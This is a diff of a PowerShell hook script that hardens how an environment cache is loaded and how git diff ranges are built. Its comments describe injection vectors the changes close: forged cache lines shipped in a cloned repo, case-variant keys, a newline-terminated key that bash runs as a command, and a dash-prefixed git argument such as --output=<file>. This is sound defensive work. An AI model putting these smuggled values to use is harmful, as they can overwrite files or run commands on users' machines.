     if (Test-Path -LiteralPath $LoopStateFile) {
         Remove-Item -Force -LiteralPath $LoopStateFile -ErrorAction SilentlyContinue
         if (Test-Path -LiteralPath $LoopStateFile) {
@@ -6439,9 +6551,9 @@ if ($HookName -eq 'before_doing') {
 # burden: it survives the next variable nobody has thought of, which is the only
 # property that matters for a list guarding an interpreter's environment.
 #
-# The namespace below is what this cache legitimately NEEDS to carry — the six
-# identity keys, the GOAL_*/BOARD_*/COLUMN_*/AGENT_NAME the server forwards, and
-# the five client-owned record families, all TASK_-prefixed. A future key
+# The names below are what this cache legitimately NEEDS to carry — the names the
+# server may send, the claim's shared base keys, and the five client-owned record
+# families. A future key
 # outside it fails CLOSED — it silently does not load — which is the correct
 # direction for this gate and why the allow-list is stated here, next to the
 # enumeration it depends on, rather than hidden in a helper.
@@ -6488,24 +6600,25 @@ if ($HookName -eq 'before_doing') {
 # degrades toward ABSENCE, which the base resolver already treats as the
 # conservative direction (no base → refuse or widen, never silently narrow), so
 # the failure mode is a wider diff rather than a wrong one.
-$script:StrideCacheKeyPattern = '^(?:(?:TASK|GOAL|BOARD|COLUMN)_[A-Za-z0-9_]*|AGENT_NAME)\z'
-# (D280 r3) Matched CASE-INSENSITIVELY, unlike the allow-list above, and the
-# asymmetry is deliberate — it is the same one Get-HookEnvFromPayload documents.
-# Case-sensitivity on the ALLOW-list is safe because it can only admit less;
-# case-sensitivity here would admit less GATING, which is the opposite. A line
-# keyed TASK_Base_Ref_42 passes the allow-list, misses a case-sensitive record
-# pattern, skips the shape gate and is exported bare — and Windows environment
-# variables are case-INsensitive, so Get-TaskBaseRefFor('42') then reads that
-# forged value. Windows is this script's only target. Reachable with no
-# promotion step at all: a cloned repo can simply ship such a .stride-env-cache.
+$script:StrideHookEnvAllow = @(
+    'TASK_ID', 'TASK_IDENTIFIER', 'TASK_TITLE', 'TASK_DESCRIPTION',
+    'TASK_STATUS', 'TASK_COMPLEXITY', 'TASK_PRIORITY', 'TASK_NEEDS_REVIEW',
+    'BOARD_ID', 'BOARD_NAME', 'COLUMN_ID', 'COLUMN_NAME', 'AGENT_NAME',
+    'GOAL_ID', 'GOAL_IDENTIFIER', 'GOAL_TITLE', 'GOAL_DESCRIPTION'
+)
+# (D600) The known names, exactly, as in the bash twin's filter_cache_records:
+# the list above, the shared base keys the claim writes, and the five per-task
+# record families.
+$script:StrideCacheKeys = $script:StrideHookEnvAllow + @(
+    'TASK_BASE_REF', 'TASK_BASE_REF_TRUSTED', 'TASK_BASE_REF_OWNER', 'TASK_BASE_REF_UNPROVEN')
+# The names are matched case-sensitively: TASK_Base_Ref_42 is another variable to
+# bash but the same one to Windows, so it is refused as unknown.
 #
 # [0-9]+, NOT [A-Za-z0-9_]+. The per-task record namespace is digits-only ids,
 # because that is all Get-TaskRecordKey (and bash's task_record_key) will build
 # a key for. Matching the wider character class swept in TASK_BASE_REF_OWNER,
 # _TRUSTED and _UNPROVEN — which are CONTROL FLAGS sharing the prefix, not
-# records, and which this file reserves precisely so they cannot collide. The
-# shape gate then refused a bare TASK_BASE_REF_OWNER and silently disabled the
-# D226 foreign-owner refusal. Caught by test 21cc; the tight class is the fix.
+# records, and which this file reserves precisely so they cannot collide.
 $script:StrideRecordKeyPattern = '^TASK_(?:BASE_REF|HEAD_REF|OWNED|NARROWED|BASE_AT)_[0-9]+\z'
 $script:StrideCacheLines = @()
 if (Test-Path $EnvCache) {
@@ -6519,7 +6632,7 @@ if (Test-Path $EnvCache) {
     # TASK_BASE_REF + _TRUSTED anchors the diff at an attacker-chosen commit.
     # Reading records makes an interior line stop being a candidate key AT ALL,
     # which closes the whole promotion class rather than an enumerated part of
-    # it — and makes this loader agree with what `. "$ENV_CACHE"` produces.
+    # it — and makes this loader agree with the bash twin's.
     #
     # Split-EnvCacheRecord throws where Get-Content merely errored, and returns
     # Ok=$false for a cache ending inside a quoted run. Loading is best-effort
@@ -6548,11 +6661,15 @@ if ($script:StrideCacheLines.Count -gt 0) {
         # (case-insensitive), the exact split the env fence at
         # Get-HookEnvFromPayload documents. Matching case-sensitively here keeps
         # the allow-list meaning one thing on both platforms.
-        if ($cacheKey -cnotmatch $script:StrideCacheKeyPattern) { continue }
-        # The shape gate, for the five client-owned record families only. A
-        # forged LF continuation is bare; a real record is quoted. Applies
-        # BEFORE unquoting, because the quotes are the evidence.
-        if ($cacheKey -match $script:StrideRecordKeyPattern -and
+        if ($script:StrideCacheKeys -cnotcontains $cacheKey -and
+            $cacheKey -cnotmatch $script:StrideRecordKeyPattern) { continue }
+        # (D600) One complete quoted value, as sq_escape writes it, and nothing
+        # before or after it: the bash twin's filter_cache_records.
+        if ($cacheValue -cnotmatch "^'[^']*(?:'\\''[^']*)*'\z") { continue }
+        # The shape gate, for the five client-owned record families only: no quote
+        # inside the value either. Applies BEFORE unquoting, because the quotes
+        # are the evidence.
+        if ($cacheKey -cmatch $script:StrideRecordKeyPattern -and
             $cacheValue -cnotmatch "^'[^']*'\z") { continue }
         # (D281) The single OUT boundary. The cache stores byte-strings; the
         # process environment wants text. Without this projection every
@@ -6656,12 +6773,8 @@ function Get-ResponsePayload {
 # (D275) The documented hook-env names, from the Variable Inventory in
 # skills/stride-workflow/hook-execution.md. Kept in lockstep with the bash
 # twin's STRIDE_HOOK_ENV_ALLOW; the two lists must hold the same 17 names.
-$script:StrideHookEnvAllow = @(
-    'TASK_ID', 'TASK_IDENTIFIER', 'TASK_TITLE', 'TASK_DESCRIPTION',
-    'TASK_STATUS', 'TASK_COMPLEXITY', 'TASK_PRIORITY', 'TASK_NEEDS_REVIEW',
-    'BOARD_ID', 'BOARD_NAME', 'COLUMN_ID', 'COLUMN_NAME', 'AGENT_NAME',
-    'GOAL_ID', 'GOAL_IDENTIFIER', 'GOAL_TITLE', 'GOAL_DESCRIPTION'
-)
+# The list itself, $script:StrideHookEnvAllow, stands above the cache loader, which
+# reads it too.
 
 function Get-HookEnvFromPayload {
     param($Payload, [string]$HookEntryName)
@@ -6694,9 +6807,7 @@ function Get-HookEnvFromPayload {
             # .NET's $ ALSO matches immediately before a trailing newline, so a
             # server key of "FOO`n" passed this gate and was concatenated
             # unescaped into "$key=", producing a bare `FOO` line that bash
-            # EXECUTES as a command name when it sources the cache. Narrow
-            # (no arguments, no path, PATH-resolved) but a genuine unescaped
-            # write reaching a shell.
+            # executed as a command name while it sourced the cache (until D600).
             if ($key -notmatch '^[A-Za-z_][A-Za-z0-9_]*\z') { continue }
             # (D226) Fenced by PREFIX, not equality. D142 excluded
             # TASK_BASE_REF as a client-only diff anchor; D226 added
@@ -7104,7 +7215,7 @@ function Invoke-GitCapture {
     # -PathType Container, not a bare Test-Path: a stray FILE named .stride
     # would otherwise satisfy the guard, skip the New-Item, and silently empty
     # every capture from then on.
-    $stageDir = Join-Path $ProjectDir '.stride'
+    $stageDir = Get-StrideDir
     try {
         if (-not (Test-Path -LiteralPath $stageDir -PathType Container)) {
             New-Item -ItemType Directory -Path $stageDir -Force -ErrorAction Stop | Out-Null
@@ -7596,6 +7707,9 @@ function Expand-OwnRanges {
         $from = $t.Substring(0, $sp)
         $to = $t.Substring($t.LastIndexOf(' ') + 1)
         if (-not $from -or -not $to) { continue }
+        # (D600) The ends can come from the env cache, and git takes an end that
+        # starts with a dash as an option: --output=<file> writes to that file.
+        if ($from.StartsWith('-') -or $to.StartsWith('-')) { continue }
         $args2 = @($GitArgs) + @($from, $to)
         if ($Path) { $args2 = $args2 + @('--', ":(literal)$Path", ':(exclude,top,icase,glob)**/.stride_auth.md') }
         $body = Get-GitDiffBody -GitArgs $args2
@@ -8028,12 +8142,12 @@ function Build-ChangedFilesSnapshot {
 # the exposure is new; test 21bb pins it.
 function Write-ChangedFilesSnapshot {
     param([string]$Json)
-    try {
-        [System.IO.File]::WriteAllText(
-            (Join-Path $ProjectDir '.stride-changed-files.json'),
-            $Json + "`n",
-            (New-Object System.Text.UTF8Encoding($false)))
-    } catch { }
+    # (D600) Not written means nothing to send: what a link of that name points at
+    # is never read as the diff.
+    $snapshotFile = Join-Path $ProjectDir '.stride-changed-files.json'
+    if (-not (Write-StrideStateFile -Dest $snapshotFile -Text ($Json + "`n"))) {
+        Remove-Item -LiteralPath $snapshotFile -Force -ErrorAction SilentlyContinue
+    }
 }
 
 # (D277) Recover an HTTP status from a thrown web exception, on BOTH hosts.
@@ -8392,10 +8506,7 @@ function Write-DiffUploadState {
         # BOM-free and LF here and neither on 5.1 - and it catches even that on
         # any Windows host. An earlier version of this comment called the whole
         # assertion inert, which talked a working guard down into a dead one.
-        [System.IO.File]::WriteAllText(
-            (Join-Path $ProjectDir '.stride-diff-upload-state'),
-            $lines + "`n",
-            (New-Object System.Text.UTF8Encoding($false)))
+        $null = Write-StrideStateFile -Dest (Join-Path $ProjectDir '.stride-diff-upload-state') -Text ($lines + "`n")
     } catch {
         # Best-effort: a failed state write must never block the hook.
     }
@@ -8475,7 +8586,7 @@ function Invoke-FinalizeAfterDoing {
     # it. It can never be uploaded (the ^\.stride/ rule excludes it), but a
     # project whose gate does `git add -A` would otherwise commit it.
     try {
-        $sweepDir = Join-Path $ProjectDir '.stride'
+        $sweepDir = Get-StrideDir
         if (Test-Path -LiteralPath $sweepDir -PathType Container) {
             # Age-gated: only sweep temps older than the after_doing budget.
             # An unconditional sweep would delete a temp a CONCURRENT hook in
@@ -9169,11 +9280,8 @@ function Invoke-SelfHealChangedFilesUpload {
     # the state file, clearing the mark.
     if ($httpCode -notmatch '^2') {
         [Console]::Error.WriteLine("stride-hook: CHANGED_FILES UPLOAD UNRESOLVED for task $(ConvertTo-PrintableForLog -Value $taskId) (HTTP $httpCode) after the before_review retry — the review will show NO file diffs. Re-run the changed_files PUT to recover.")
-        try {
-            Add-Content -Path (Join-Path $ProjectDir '.stride-diff-upload-state') -Value 'unresolved=yes' -Encoding UTF8
-        } catch {
-            # Best-effort: a failed marker write must never block the hook.
-        }
+        # Best-effort: a failed marker write must never block the hook.
+        $null = Write-StrideStateFile -Dest (Join-Path $ProjectDir '.stride-diff-upload-state') -Text "unresolved=yes`n" -Append
     }
 }
 
@@ -9641,7 +9749,7 @@ function Write-AfterGoalUnresolved {
     $ctx = Get-AfterGoalFailureContext
     [Console]::Error.WriteLine("stride-hook: AFTER_GOAL UNRESOLVED — $ctx")
     try {
-        $dir = Join-Path $ProjectDir '.stride'
+        $dir = Get-StrideDir
         if (-not (Test-Path $dir)) {
             New-Item -ItemType Directory -Path $dir -Force -ErrorAction Stop | Out-Null
         }
@@ -9652,7 +9760,7 @@ function Write-AfterGoalUnresolved {
             "goal_identifier=$($env:GOAL_IDENTIFIER)"
             "detail=$ctx"
         )
-        Set-Content -Path (Join-Path $dir 'after-goal-unresolved') -Value $lines -Encoding UTF8 -ErrorAction Stop
+        $null = Write-StrideStateFile -Dest (Join-Path $dir 'after-goal-unresolved') -Text (($lines -join "`n") + "`n")
     } catch {
         # Best-effort — the stderr notice above already carries the report.
     }
@@ -9682,7 +9790,7 @@ function Invoke-AfterGoalSection {
         # or absent ## after_goal also returns 0 without running anything, and
         # plugin mode ships exactly that empty fence — gating on the exit code
         # alone erased a real report after a mode swap.
-        $agMarker = Join-Path (Join-Path $ProjectDir '.stride') 'after-goal-unresolved'
+        $agMarker = Join-Path (Get-StrideDir) 'after-goal-unresolved'
         if (Test-Path $agMarker) {
             Remove-Item -Force -LiteralPath $agMarker -ErrorAction SilentlyContinue
         }
